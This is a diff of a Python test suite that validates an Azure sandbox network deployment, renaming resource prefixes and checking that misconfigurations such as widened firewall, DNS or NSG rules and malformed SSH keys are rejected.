     "private-in-comment": (PLACEHOLDER_SSH_PUBLIC_KEY + " PRIVATE", "is not a one-line OpenSSH public key"),
     "two-lines": (PLACEHOLDER_SSH_PUBLIC_KEY + "\n" + PLACEHOLDER_SSH_PUBLIC_KEY, "is not a one-line OpenSSH public key"),
@@ -5752,15 +5752,15 @@ _BAD_PUSH_KEYS = {
 def test_deploy_script_refuses_a_bad_push_host_key_before_any_az_call(case, tmp_path):
     value, message = _BAD_PUSH_KEYS[case]
     for args in ((), ("--apply",)):
-        proc, calls = _run_deploy(tmp_path, *args, env_extra={"LF_POC_PUSH_HOST_SSH_PUBLIC_KEY": value})
+        proc, calls = _run_deploy(tmp_path, *args, env_extra={"FAP_POC_PUSH_HOST_SSH_PUBLIC_KEY": value})
         assert proc.returncode == 1, proc.stdout
         assert message in proc.stderr, proc.stderr
         assert calls == [], calls
 
 
 def test_deploy_script_accepts_a_commented_push_host_key(tmp_path):
-    key = PLACEHOLDER_SSH_PUBLIC_KEY + " lf-push-placeholder"
-    proc, calls = _run_deploy(tmp_path, env_extra={"LF_POC_PUSH_HOST_SSH_PUBLIC_KEY": key})
+    key = PLACEHOLDER_SSH_PUBLIC_KEY + " fap-push-placeholder"
+    proc, calls = _run_deploy(tmp_path, env_extra={"FAP_POC_PUSH_HOST_SSH_PUBLIC_KEY": key})
     assert proc.returncode == 0, proc.stderr
     (what_if,) = [c for c in calls if _is(c, "deployment", "sub", "what-if")]
     assert _params(what_if) == [f"pushHostSshPublicKey={key}"], what_if
@@ -5800,10 +5800,10 @@ def test_deploy_script_apply_refuses_a_push_host_key_that_differs_from_the_deplo
     env = {**_RG_WITHOUT_ENV, "AZ_STUB_VM_KEY": OTHER_SSH_PUBLIC_KEY}
     proc, calls = _run_deploy(tmp_path, "--apply", env_extra=env)
     assert proc.returncode == 1, proc.stdout
-    assert "differs from the key deployed on vm-lf-push" in proc.stderr, proc.stderr
+    assert "differs from the key deployed on vm-fap-push" in proc.stderr, proc.stderr
     assert not any(c[0] == "deployment" for c in calls), calls
     (show,) = [c for c in calls if _is(c, "resource", "show")]
-    assert "vm-lf-push" in show and "properties.osProfile.linuxConfiguration.ssh.publicKeys[0].keyData" in show, show
+    assert "vm-fap-push" in show and "properties.osProfile.linuxConfiguration.ssh.publicKeys[0].keyData" in show, show
     for key in (OTHER_SSH_PUBLIC_KEY, PLACEHOLDER_SSH_PUBLIC_KEY):
         assert key.split()[1] not in proc.stdout + proc.stderr, "an SSH key was printed"
     _assert_no_side_effect_calls(calls)
@@ -5830,9 +5830,9 @@ def test_deploy_script_accepts_the_deployed_push_host_key_whatever_its_comment(t
 @pytest.mark.parametrize("env_extra, message", [
     ({"AZ_STUB_VM_COUNT": "1"}, "exists but reports no usable SSH public key"),
     ({"AZ_STUB_VM_KEY": "None"}, "exists but reports no usable SSH public key"),
-    ({"AZ_STUB_VM_COUNT": "2"}, "unexpected count of virtual machines named vm-lf-push"),
+    ({"AZ_STUB_VM_COUNT": "2"}, "unexpected count of virtual machines named vm-fap-push"),
     ({"AZ_STUB_VM_KEY": PLACEHOLDER_SSH_PUBLIC_KEY, "AZ_STUB_VM_SHOW_ERROR": "(AuthorizationFailed) stub"},
-     "could not read push host vm-lf-push's SSH public key"),
+     "could not read push host vm-fap-push's SSH public key"),
 ], ids=["empty-key", "none-key", "two-vms", "show-error"])
 def test_deploy_script_stops_on_an_unclear_push_host_lookup(env_extra, message, tmp_path):
     for args in ((), ("--apply",)):
@@ -5998,14 +5998,14 @@ def _check_what_if_dns(by_type: dict, vnet: dict, registries: dict, gateway_env:
     _check_dns_rule_actions(rules)
     assert {k: v[:3] for k, v in rules.items()} == EXPECTED_DNS_RULES, f"DNS rules drifted: { {k: v[:3] for k, v in rules.items()} }"
     assert set(lists) == {v[2] for v in EXPECTED_DNS_RULES.values()}, f"DNS domain lists drifted: {sorted(lists)}"
-    allow = lists["dnsdl-lf-allow"]
+    allow = lists["dnsdl-fap-allow"]
     _check_dns_parent_rule(allow)
     names = {"<gateway-registry>": registries["gateway"]["name"], "<sandbox-registry>": registries["sandbox"]["name"],
              "<location>": _const("location")}
     want = [functools.reduce(lambda d, kv: d.replace(*kv), names.items(), d) for d in EXPECTED_DNS_ALLOWLIST]
     assert sorted(allow) == sorted(want), f"DNS allowlist drifted: {sorted(set(allow) ^ set(want))}"
-    assert lists["dnsdl-lf-block-all"] == list(DNS_BLOCK_ALL), f"DNS block-all list drifted: {lists['dnsdl-lf-block-all']}"
-    gateway = lists["dnsdl-lf-gateway"]
+    assert lists["dnsdl-fap-block-all"] == list(DNS_BLOCK_ALL), f"DNS block-all list drifted: {lists['dnsdl-fap-block-all']}"
+    gateway = lists["dnsdl-fap-gateway"]
     if first_deploy:
         assert len(gateway) == 1 and _UNRESOLVED_GATEWAY_DOMAIN.fullmatch(gateway[0]), f"DNS gateway list drifted: {gateway}"
     else:
@@ -6527,7 +6527,7 @@ def _as_deployed(result: dict, change_type: str = "NoChange", static_ip: str = S
             c["after"]["properties"].update(provisioningState="Succeeded", subnets=[{"id": "z"}])
             for route in c["after"]["properties"]["routes"]:
                 route["properties"].update(provisioningState="Succeeded", hasBgpOverride=False)
-        if c["after"]["type"] == "Microsoft.Network/dnsResolverDomainLists" and c["after"]["name"] == "dnsdl-lf-gateway":
+        if c["after"]["type"] == "Microsoft.Network/dnsResolverDomainLists" and c["after"]["name"] == "dnsdl-fap-gateway":
             # Resolved once the gateway environment exists.
             c["after"]["properties"]["domains"] = [f"{SIM_GATEWAY_DOMAIN}."]
         if c["after"]["type"] == "Microsoft.Storage/storageAccounts":
@@ -6591,11 +6591,11 @@ def _synthetic_what_if(gateway_static_ip: str = "") -> dict:
     pip_ids = [prov + f"Microsoft.Network/publicIPAddresses/pip-{FIREWALL_NAME}{sfx}" for sfx in ("", "-mgmt")]
     dns_id = prov + "Microsoft.Network/dnsResolverPolicies/" + DNS_POLICY
     dl_ids = {v[2]: prov + "Microsoft.Network/dnsResolverDomainLists/" + v[2] for v in EXPECTED_DNS_RULES.values()}
-    st_id = prov + "Microsoft.Storage/storageAccounts/stlfflowsynthetic"
+    st_id = prov + "Microsoft.Storage/storageAccounts/stfapflowsynthetic"
     nw_rg = _const("networkWatcherResourceGroupName")
     flow_log_id = (f"/subscriptions/{_FAKE_SUB}/resourceGroups/{nw_rg}/providers/Microsoft.Network/networkWatchers/"
                    f"{_network_watcher_name()}/flowLogs/{FLOW_LOG_NAME}")
-    vnet_id = prov + "Microsoft.Network/virtualNetworks/vnet-lf-agent-poc"
+    vnet_id = prov + "Microsoft.Network/virtualNetworks/vnet-fap-agent-poc"
     env_ids = {name: prov + "Microsoft.App/managedEnvironments/" + name for name in ENVIRONMENTS}
     acr_ids = {role: prov + f"Microsoft.ContainerRegistry/registries/{pfx}synthetic"
                for role, pfx in REGISTRY_NAME_PREFIXES.items()}
@@ -6664,12 +6664,12 @@ def _synthetic_what_if(gateway_static_ip: str = "") -> dict:
                        for cname, (cprio, action, rules) in colls.items()]})
 
     def domain_list(name: str) -> dict:
-        domains = {"dnsdl-lf-allow": [d.replace("<gateway-registry>", acr_ids["gateway"].rsplit("/", 1)[-1])
+        domains = {"dnsdl-fap-allow": [d.replace("<gateway-registry>", acr_ids["gateway"].rsplit("/", 1)[-1])
                                       .replace("<sandbox-registry>", acr_ids["sandbox"].rsplit("/", 1)[-1])
                                       .replace("<location>", loc) for d in EXPECTED_DNS_ALLOWLIST],
-                   "dnsdl-lf-block-all": list(DNS_BLOCK_ALL),
+                   "dnsdl-fap-block-all": list(DNS_BLOCK_ALL),
                    # Unevaluated before the first deploy, as in the live answer.
-                   "dnsdl-lf-gateway": [f"[format('{{0}}.', reference('{env_ids[GATEWAY_ENV]}', '2024-03-01').defaultDomain)]"]}
+                   "dnsdl-fap-gateway": [f"[format('{{0}}.', reference('{env_ids[GATEWAY_ENV]}', '2024-03-01').defaultDomain)]"]}
         return res("Microsoft.Network/dnsResolverDomainLists", dl_ids[name], location=loc,
                    properties={"domains": domains[name]})
 
@@ -6856,7 +6856,7 @@ def _wi_unsupported(r):
 def _wi_outside_rg(r):
     _add_create(r, "Microsoft.ManagedIdentity/userAssignedIdentities",
                 f"/subscriptions/{_FAKE_SUB}/resourceGroups/rg-other/providers/"
-                "Microsoft.ManagedIdentity/userAssignedIdentities/id-lf-gateway")
+                "Microsoft.ManagedIdentity/userAssignedIdentities/id-fap-gateway")
 
 
 def _wi_modify_without_after(r):
@@ -7409,7 +7409,7 @@ def _wi_push_host_os(r) -> dict:
 
 
 def _wi_push_host_gets_gateway_identity(r):
-    gateway = next(c["after"]["id"] for c in r["changes"] if (c.get("after") or {}).get("name") == "id-lf-gateway")
+    gateway = next(c["after"]["id"] for c in r["changes"] if (c.get("after") or {}).get("name") == "id-fap-gateway")
     _wi_vm(r)["identity"]["userAssignedIdentities"][gateway] = {}
 
 
@@ -7419,7 +7419,7 @@ def _wi_push_identity_on_job(r):
 
 
 def _wi_acrpush_for_gateway_identity(r):
-    gw = next(c["after"] for c in r["changes"] if (c.get("after") or {}).get("name") == "id-lf-gateway")
+    gw = next(c["after"] for c in r["changes"] if (c.get("after") or {}).get("name") == "id-fap-gateway")
     marks = {gw["id"].lower(), str((gw.get("properties") or {}).get("principalId", gw["id"])).lower()}
     for c in r["changes"]:
         a = c.get("after") or {}
@@ -7489,7 +7489,7 @@ def _wi_init_containers_cased_with_a_tag(r):
 
 def _wi_init_containers_unresolved_reference(r):
     _wi_job_template(r)["InitContainers"] = (
-        "[reference(resourceId('Microsoft.Resources/deployments', 'lf-poc-flow-log-storage'), '2025-04-01').outputs.init.value]")
+        "[reference(resourceId('Microsoft.Resources/deployments', 'fap-poc-flow-log-storage'), '2025-04-01').outputs.init.value]")
 
 
 def _wi_duplicate_case_key(r):
@@ -7512,7 +7512,7 @@ WHAT_IF_NEGATIVES = {
     "extra-create-public-ip": (_wi_extra_public_ip, r"what-if inventory drifted"),
     "delete": (_wi_delete, r"^Delete: "),
     "unsupported": (_wi_unsupported, r"^Unsupported: "),
-    "create-outside-rg": (_wi_outside_rg, r"outside rg-lf-agent-poc"),
+    "create-outside-rg": (_wi_outside_rg, r"outside rg-fap-agent-poc"),
     "modify-without-after": (_wi_modify_without_after, r"Modify without an `after` payload"),
     "owner-role": (_wi_owner_role, r"role is not AcrPull"),
     "nsg-rule-widened": (_wi_nsg_widened, r"Outbound AllowPlatformAzureMonitorOutbound: .*'Internet'"),
@@ -7546,9 +7546,9 @@ WHAT_IF_NEGATIVES = {
     "dns-zone-in-region": (_wi_dns_zone_regional, r"resource placed outside global: .*privateDnsZones/.* location=swedencentral"),
     "nsg-acr-service-tag-readded": (lambda r: _wi_nsg_add_outbound(r, "AllowPlatformAcrPullOutbound",
                                                                    "AzureContainerRegistry.SwedenCentral", 240),
-                                    r"nsg-lf-aca-infra Outbound rules drifted: .*'AllowPlatformAcrPullOutbound'"),
+                                    r"nsg-fap-aca-infra Outbound rules drifted: .*'AllowPlatformAcrPullOutbound'"),
     "nsg-storage-service-tag-added": (lambda r: _wi_nsg_add_outbound(r, "AllowStorageOutbound", "Storage.SwedenCentral", 250),
-                                      r"nsg-lf-aca-infra Outbound rules drifted: .*'AllowStorageOutbound'"),
+                                      r"nsg-fap-aca-infra Outbound rules drifted: .*'AllowStorageOutbound'"),
     "nsg-pe-rule-whole-vnet": (lambda r: _wi_pe_rule_to(r, EXPECTED_MAIN_PARAMS["vnetAddressPrefix"]),
                                r"Outbound AllowAcrRegistryEndpointOutbound: .*'10\.40\.0\.0/16'"),
     "nsg-pe-rule-whole-pe-subnet": (lambda r: _wi_pe_rule_to(r, EXPECTED_MAIN_PARAMS["privateEndpointSubnetPrefix"]),
@@ -7561,13 +7561,13 @@ WHAT_IF_NEGATIVES = {
     "pe-extra-ip-config": (_wi_pe_extra_ip_config, r"gateway private endpoint IP configurations drifted: .*'10\.40\.1\.8'"),
     "pe-ip-configs-removed": (_wi_pe_ip_configs_removed, r"gateway private endpoint IP configurations drifted: \[\]"),
     "pe-subnet-nsg-detached": (_wi_pe_subnet_nsg_detached,
-                               r"subnet snet-private-endpoints is not bound to its NSG nsg-lf-private-endpoints"),
+                               r"subnet snet-private-endpoints is not bound to its NSG nsg-fap-private-endpoints"),
     "pe-subnet-policies-disabled": (_wi_pe_subnet_policies,
                                     r"private-endpoint subnet network policies drifted: [']Disabled[']"),
     "extra-subnet": (_wi_extra_subnet, r"subnets drifted: \['snet-aca-infra', 'snet-private-endpoints', 'snet-aca-sandbox', "
                                         r"'AzureFirewallSubnet', 'AzureFirewallManagementSubnet', 'snet-build', 'snet-other'\]"),
     "env-on-private-endpoint-subnet": (_wi_env_on_pe_subnet,
-                                       r"environment subnet is not the pinned subnet: cae-lf-agent-poc: .*snet-private-endpoints"),
+                                       r"environment subnet is not the pinned subnet: cae-fap-agent-poc: .*snet-private-endpoints"),
     "law-local-auth-enabled": (_wi_law_local_auth, r"workspace local auth is not disabled"),
     "system-assigned-identity": (_wi_system_assigned_identity, r"resource carries a managed identity block"),
     "env-foreign-subnet": (_wi_foreign_subnet, r"environment subnet is not the pinned subnet: .*vnet-other"),
@@ -7576,15 +7576,15 @@ WHAT_IF_NEGATIVES = {
     "law-sku-changed": (_wi_law_sku_read_back, r"workspace SKU drifted: .*'Standalone'"),
     # WI#24: the sandbox environment on its own subnet and NSG.
     "sandbox-env-on-gateway-subnet": (_wi_sandbox_env_on_gateway_subnet,
-                                      r"environment subnet is not the pinned subnet: cae-lf-sandbox: .*snet-aca-infra"),
+                                      r"environment subnet is not the pinned subnet: cae-fap-sandbox: .*snet-aca-infra"),
     "sandbox-env-shares-gateway-infrastructure-rg": (_wi_sandbox_env_shares_infra_rg,
-                                                     r"environment infrastructure resource group drifted: rg-lf-agent-poc-aca-infra"),
-    "sandbox-env-mtls-off": (_wi_sandbox_env_mtls_off, r"mTLS between apps is off: cae-lf-sandbox"),
+                                                     r"environment infrastructure resource group drifted: rg-fap-agent-poc-aca-infra"),
+    "sandbox-env-mtls-off": (_wi_sandbox_env_mtls_off, r"mTLS between apps is off: cae-fap-sandbox"),
     "sandbox-env-diag-missing": (_wi_sandbox_diag_missing, r"what-if inventory drifted: .*'Microsoft.Insights/diagnosticSettings': 3"),
     "sandbox-subnet-on-pe-nsg": (_wi_sandbox_subnet_on_nsg(PE_NSG),
-                                 r"subnet snet-aca-sandbox is not bound to its NSG nsg-lf-aca-sandbox"),
+                                 r"subnet snet-aca-sandbox is not bound to its NSG nsg-fap-aca-sandbox"),
     "sandbox-subnet-on-gateway-nsg": (_wi_sandbox_subnet_on_nsg(GATEWAY_NSG),
-                                      r"subnet snet-aca-sandbox is not bound to its NSG nsg-lf-aca-sandbox"),
+                                      r"subnet snet-aca-sandbox is not bound to its NSG nsg-fap-aca-sandbox"),
     "sandbox-nsg-internet-rule": (lambda r: _wi_nsg_add_outbound(r, "AllowSandboxWebOutbound", "Internet", 300, SANDBOX_NSG),
                                   r"sandbox NSG allows a forbidden destination: AllowSandboxWebOutbound -> Internet"),
     "sandbox-nsg-azurecloud-rule": (lambda r: _wi_nsg_add_outbound(r, "AllowSandboxAzureOutbound", "AzureCloud", 300,
@@ -7597,32 +7597,32 @@ WHAT_IF_NEGATIVES = {
         _wi_sandbox_rule_to("AllowSandboxPlatformMcrOutbound", "Internet"),
         r"sandbox NSG allows a forbidden destination: AllowSandboxPlatformMcrOutbound -> Internet"),
     "sandbox-nsg-gateway-rule-whole-vnet": (_wi_sandbox_rule_to("AllowGatewayOutbound", EXPECTED_MAIN_PARAMS["vnetAddressPrefix"]),
-                                            r"nsg-lf-aca-sandbox Outbound AllowGatewayOutbound: .*'10\.40\.0\.0/16'"),
+                                            r"nsg-fap-aca-sandbox Outbound AllowGatewayOutbound: .*'10\.40\.0\.0/16'"),
     "sandbox-nsg-reaches-gateway-registry": (
         _wi_sandbox_rule_to("AllowSandboxAcrRegistryEndpointOutbound", EXPECTED_ENDPOINT_IPS["registryEndpointIp"]),
-        r"nsg-lf-aca-sandbox Outbound AllowSandboxAcrRegistryEndpointOutbound: .*'10\.40\.1\.4'"),
-    "sandbox-nsg-dns-any-port": (_wi_sandbox_dns_any_port, r"nsg-lf-aca-sandbox Outbound AllowSandboxAzureDnsOutbound: "),
+        r"nsg-fap-aca-sandbox Outbound AllowSandboxAcrRegistryEndpointOutbound: .*'10\.40\.1\.4'"),
+    "sandbox-nsg-dns-any-port": (_wi_sandbox_dns_any_port, r"nsg-fap-aca-sandbox Outbound AllowSandboxAzureDnsOutbound: "),
     "gateway-nsg-inbound-from-whole-vnet": (_wi_gateway_inbound_from(EXPECTED_MAIN_PARAMS["vnetAddressPrefix"]),
-                                            r"nsg-lf-aca-infra Inbound AllowSandboxToGatewayInbound: .*'10\.40\.0\.0/16'"),
+                                            r"nsg-fap-aca-infra Inbound AllowSandboxToGatewayInbound: .*'10\.40\.0\.0/16'"),
     "pe-nsg-allows-outbound": (_wi_pe_nsg_allows_outbound,
-                               r"nsg-lf-private-endpoints Outbound rules drifted: .*'AllowEndpointOutbound'"),
+                               r"nsg-fap-private-endpoints Outbound rules drifted: .*'AllowEndpointOutbound'"),
     # WI#24: the anonymous-pull sandbox registry, its endpoint, and no role assignment on it.
     "sandbox-acr-anonymous-pull-off": (_wi_sandbox_acr_anonymous_pull_off,
                                        r"sandbox registry properties drifted: anonymousPullEnabled=False"),
     "sandbox-acr-public-network-access": (_wi_sandbox_acr_public_access,
                                           r"sandbox registry public network access is not disabled: [']Enabled[']"),
     "sandbox-acr-admin-user": (_wi_sandbox_acr_admin_user, r"sandbox registry admin user is enabled: True"),
-    "acrpull-on-sandbox-registry": (_wi_acrpull_on_sandbox_registry, r"role assignment not scoped to the registry: .*acrlfsandbox"),
+    "acrpull-on-sandbox-registry": (_wi_acrpull_on_sandbox_registry, r"role assignment not scoped to the registry: .*acrfapsandbox"),
     "sandbox-pe-on-gateway-endpoint-ips": (_wi_sandbox_pe_on_gateway_ips,
                                            r"sandbox private endpoint IP configurations drifted: .*'10\.40\.1\.4'"),
     "sandbox-pe-targets-gateway-registry": (_wi_sandbox_pe_targets_gateway_registry,
-                                            r"gateway registry has more than one private endpoint: .*pe-acrlfsandbox"),
+                                            r"gateway registry has more than one private endpoint: .*pe-acrfapsandbox"),
     "sandbox-pe-in-sandbox-subnet": (_wi_sandbox_pe_in_sandbox_subnet,
                                      r"sandbox private endpoint is not in the private-endpoint subnet: .*snet-aca-sandbox"),
     # The Unsupported exception is exactly the gateway DNS module before the gateway environment exists.
     "unsupported-gateway-dns-on-deployed-env": (_wi_unsupported_on_deployed_env,
                                                 r"Unsupported gateway DNS changes on a deployed gateway environment"),
-    "unsupported-dns-named-from-sandbox-env": (_wi_unsupported_from_sandbox_env, r"^Unsupported: .*cae-lf-sandbox"),
+    "unsupported-dns-named-from-sandbox-env": (_wi_unsupported_from_sandbox_env, r"^Unsupported: .*cae-fap-sandbox"),
     "unsupported-other-module": (_wi_unsupported_other_module, r"^Unsupported: .*resources\.network\."),
     "unsupported-dns-id-in-other-rg": (_wi_unsupported_dns_in_other_rg, r"^Unsupported: .*rg-other"),
     "unsupported-dns-id-shape-not-the-symbol": (_wi_unsupported_dns_wrong_shape, r"^Unsupported: .*virtualNetworkLinks"),
@@ -7640,18 +7640,18 @@ WHAT_IF_NEGATIVES = {
     "firewall-network-rule": (_wi_fw_network_rule, r"firewall rule sandbox-any is not an application rule: NetworkRule"),
     "firewall-on-sandbox-subnet": (_wi_fw_on_sandbox_subnet,
                                    r"firewall data IP configuration is not on AzureFirewallSubnet: .*snet-aca-sandbox"),
-    "public-ip-unattached": (_wi_fw_public_ip_unattached, r"public IP not attached to the firewall: .*pip-afw-lf-agent-poc-mgmt"),
+    "public-ip-unattached": (_wi_fw_public_ip_unattached, r"public IP not attached to the firewall: .*pip-afw-fap-agent-poc-mgmt"),
     "firewall-private-ip-not-next-hop": (_wi_fw_private_ip_off_route,
                                          r"firewall private IP 10\.40\.3\.5 is not the routes' next hop 10\.40\.3\.4"),
     "firewall-policy-standard": (_wi_fw_policy_standard, r"firewall policy drifted: \{'tier': 'Standard'\}"),
     # WI#16: routes and the firewall subnets.
-    "route-default-removed": (_wi_route_default_removed, r"route table rt-lf-aca-sandbox routes drifted"),
+    "route-default-removed": (_wi_route_default_removed, r"route table rt-fap-aca-sandbox routes drifted"),
     "route-widened-over-registry-endpoints": (_wi_route_over_endpoints,
-                                              r"route wider than /32 covers registry endpoints: rt-lf-aca-sandbox "
+                                              r"route wider than /32 covers registry endpoints: rt-fap-aca-sandbox "
                                               r"pe-subnet-via-firewall 10\.40\.1\.0/27"),
-    "route-propagation-on": (_wi_route_propagation, r"route table rt-lf-aca-sandbox propagates gateway routes"),
+    "route-propagation-on": (_wi_route_propagation, r"route table rt-fap-aca-sandbox propagates gateway routes"),
     "route-table-detached": (_wi_route_table_detached,
-                             r"subnet snet-aca-sandbox is not bound to its route table rt-lf-aca-sandbox"),
+                             r"subnet snet-aca-sandbox is not bound to its route table rt-fap-aca-sandbox"),
     "firewall-subnet-nsg": (_wi_firewall_subnet_nsg, r"firewall subnet AzureFirewallSubnet drifted: sets \['networkSecurityGroup'\]"),
     # WI#16: the DNS resolver policy.
     "dns-policy-unlinked": (_wi_dns_policy_unlinked,
@@ -7659,11 +7659,11 @@ WHAT_IF_NEGATIVES = {
     "dns-policy-linked-to-other-vnet": (_wi_dns_link_other_vnet, r"DNS policy is not linked to the PoC VNet: .*vnet-other"),
     "dns-block-all-alert": (_wi_dns_block_all_action("Alert"), r"'\.' is not Block: Alert \(block-all\)"),
     "dns-block-all-allow": (_wi_dns_block_all_action("Allow"), r"'\.' is not Block: Allow \(block-all\)"),
-    "dns-parent-entry-azurecr-io": (lambda r: _wi_dns_list(r, "dnsdl-lf-allow").append("azurecr.io."),
+    "dns-parent-entry-azurecr-io": (lambda r: _wi_dns_list(r, "dnsdl-fap-allow").append("azurecr.io."),
                                     r"DNS allowlist entry 'azurecr\.io\.' is or contains the customer-nameable zone azurecr\.io"),
-    "dns-allowlist-extra-name": (lambda r: _wi_dns_list(r, "dnsdl-lf-allow").append("example.com."),
+    "dns-allowlist-extra-name": (lambda r: _wi_dns_list(r, "dnsdl-fap-allow").append("example.com."),
                                  r"DNS allowlist drifted: \['example\.com\.'\]"),
-    "dns-block-list-narrowed": (lambda r: _wi_dns_list(r, "dnsdl-lf-block-all").__setitem__(0, "example.com."),
+    "dns-block-list-narrowed": (lambda r: _wi_dns_list(r, "dnsdl-fap-block-all").__setitem__(0, "example.com."),
                                 r"no rule blocks '\.'"),
     "privatelink-link-internet-fallback": (_wi_privatelink_internet_fallback,
                                            r"private DNS zone link falls back to internet resolution: [']NxDomainRedirect[']"),
@@ -7673,23 +7673,23 @@ WHAT_IF_NEGATIVES = {
     "storage-shared-key-on": (lambda r: _wi_storage(r).__setitem__("allowSharedKeyAccess", True),
                               r"flow-log storage drifted: allowSharedKeyAccess=True"),
     "storage-network-acl-allow": (_wi_storage_acl_allow, r"flow-log storage drifted: networkAcls=.*'Allow'"),
-    "create-in-network-watcher-rg": (_wi_create_in_network_watcher_rg, r"outside rg-lf-agent-poc: .*connectionMonitors/sneaky"),
+    "create-in-network-watcher-rg": (_wi_create_in_network_watcher_rg, r"outside rg-fap-agent-poc: .*connectionMonitors/sneaky"),
     # WI#16: the probe job.
     "probe-job-unpinned-image": (_wi_job_image, r"probe job image drifted: \['mcr\.microsoft\.com/azurelinux/base/core:3\.0'\]"),
-    "probe-job-identity": (_wi_job_identity, r"resource carries a managed identity block: .*jobs/job-lf-egress-probe"),
-    "probe-job-in-gateway-env": (_wi_job_in_gateway_env, r"probe job is not in the sandbox environment: .*cae-lf-agent-poc"),
+    "probe-job-identity": (_wi_job_identity, r"resource carries a managed identity block: .*jobs/job-fap-egress-probe"),
+    "probe-job-in-gateway-env": (_wi_job_in_gateway_env, r"probe job is not in the sandbox environment: .*cae-fap-agent-poc"),
     "second-job": (_wi_second_job, r"what-if inventory drifted: .*'Microsoft.App/jobs': 2"),
     # WI#16: the workspaces' cap alerts, and where the logs go.
-    "cap-alert-disabled": (_wi_cap_alert_disabled, r"cap alert drifted: log-lf-agent-poc: \(False"),
+    "cap-alert-disabled": (_wi_cap_alert_disabled, r"cap alert drifted: log-fap-agent-poc: \(False"),
     "sandbox-env-logs-to-gateway-workspace": (_wi_sandbox_logs_to(GATEWAY_WORKSPACE),
-                                              r"diagnostic setting of cae-lf-sandbox sends to .*log-lf-agent-poc, not log-lf-sandbox-console"),
+                                              r"diagnostic setting of cae-fap-sandbox sends to .*log-fap-agent-poc, not log-fap-sandbox-console"),
     "sandbox-env-logs-to-evidence-workspace": (_wi_sandbox_logs_to(EGRESS_WORKSPACE),
-                                               r"diagnostic setting of cae-lf-sandbox sends to .*log-lf-sandbox-egress, not "
-                                               r"log-lf-sandbox-console"),
+                                               r"diagnostic setting of cae-fap-sandbox sends to .*log-fap-sandbox-egress, not "
+                                               r"log-fap-sandbox-console"),
     "dns-diag-not-dedicated": (lambda r: _wi_diag_on(r, f"/dnsResolverPolicies/{DNS_POLICY}/").__setitem__(
-        "logAnalyticsDestinationType", None), r"diagnostic setting destination type drifted: dnspol-lf-agent-poc: None"),
+        "logAnalyticsDestinationType", None), r"diagnostic setting destination type drifted: dnspol-fap-agent-poc: None"),
     "firewall-diag-not-dedicated": (_wi_firewall_diag_not_dedicated,
-                                    r"diagnostic setting destination type drifted: afw-lf-agent-poc: None"),
+                                    r"diagnostic setting destination type drifted: afw-fap-agent-poc: None"),
     # ---- WI#27
     "push-host-public-ip": (_wi_push_host_public_ip, r"push host NIC carries a public IP"),
     "push-host-in-sandbox-subnet": (_wi_push_host_in_sandbox_subnet, r"push host NIC is not in snet-build"),
@@ -7704,7 +7704,7 @@ WHAT_IF_NEGATIVES = {
     "acrpush-for-the-gateway-identity": (_wi_acrpush_for_gateway_identity, r"role is not AcrPull: .*8311e382"),
     "acrpush-at-resource-group-scope": (_wi_acrpush_at_rg_scope, r"AcrPush not scoped to a registry"),
     "build-subnet-delegated": (_wi_build_subnet_delegated, r"push host subnet is delegated"),
-    "build-nsg-ssh-inbound": (_wi_build_nsg_ssh_inbound, r"nsg-lf-build Inbound rules drifted"),
+    "build-nsg-ssh-inbound": (_wi_build_nsg_ssh_inbound, r"nsg-fap-build Inbound rules drifted"),
     "firewall-build-docker-hub": (_wi_firewall_build_docker_hub, r"firewall rules drifted: rcg-build: .*registry-1\.docker\.io"),
     "image-by-tag-anywhere": (_wi_image_by_tag_anywhere,
                               r"image reference is not pinned by digest: mcr\.microsoft\.com/k8se/quickstart:latest"),
@@ -7720,18 +7720,18 @@ WHAT_IF_NEGATIVES = {
     # ---- WI#27 fix round 2 (security N1, reviewer N6)
     "image-uppercase-host-in-a-job": (_wi_image_uppercase_host_in_a_job,
                                       r"image reference is not pinned by digest: MCR\.microsoft\.com/k8se/quickstart:latest"),
-    "expression-valued-key-in-a-job": (_wi_expression_key_in_a_job, r"expression-valued key in job-lf-egress-probe"),
+    "expression-valued-key-in-a-job": (_wi_expression_key_in_a_job, r"expression-valued key in job-fap-egress-probe"),
     # ---- WI#27 fix round 3 (allowlist by construction)
     "init-containers-cased-with-a-tag": (_wi_init_containers_cased_with_a_tag,
                                          r"image reference is not pinned by digest: mcr\.microsoft\.com/k8se/quickstart:latest"),
     "init-containers-unresolved-reference": (_wi_init_containers_unresolved_reference,
-                                             r"unresolved expression in the what-if payload of job-lf-egress-probe at "
+                                             r"unresolved expression in the what-if payload of job-fap-egress-probe at "
                                              r"properties\.template\.initcontainers: \[reference\("),
     "duplicate-case-key": (_wi_duplicate_case_key,
-                           r"duplicate key in job-lf-egress-probe at properties\.template\.containers\[\*\]: "
+                           r"duplicate key in job-fap-egress-probe at properties\.template\.containers\[\*\]: "
                            r"'command' and 'Command' are equal after case-folding"),
     "dotless-i-image-key": (_wi_dotless_i_image_key,
-                            r"non-ASCII key in job-lf-egress-probe at properties\.template\.initcontainers\[\*\]: '\u0131mage'"),
+                            r"non-ASCII key in job-fap-egress-probe at properties\.template\.initcontainers\[\*\]: '\u0131mage'"),
     "registry-less-init-image": (_wi_registry_less_init_image, r"image reference is not pinned by digest: alpine:3"),
 }
 
@@ -7884,9 +7884,9 @@ def test_subscription_what_if_validates_without_creating_anything():
     sub_id = json.loads(acct.stdout)["id"]
 
     # what-if is read-only: no deployment, no resource group, nothing is created. With
-    # LF_POC_GATEWAY_STATIC_IP set it previews the operator's second pass, like infra/deploy.sh.
+    # FAP_POC_GATEWAY_STATIC_IP set it previews the operator's second pass, like infra/deploy.sh.
     argv = ["deployment", "sub", "what-if", "--subscription", SUBSCRIPTION, "--location", _const("location"),
-            "--name", "lf-poc-whatif-test", "--template-file", str(MAIN),
+            "--name", "fap-poc-whatif-test", "--template-file", str(MAIN),
             "--result-format", "FullResourcePayloads", "--no-pretty-print", "-o", "json"]
     # WI#27: the push host's key is required; the placeholder is no key material (see its comment).
     argv += ["--parameters", f"pushHostSshPublicKey={PLACEHOLDER_SSH_PUBLIC_KEY}"]
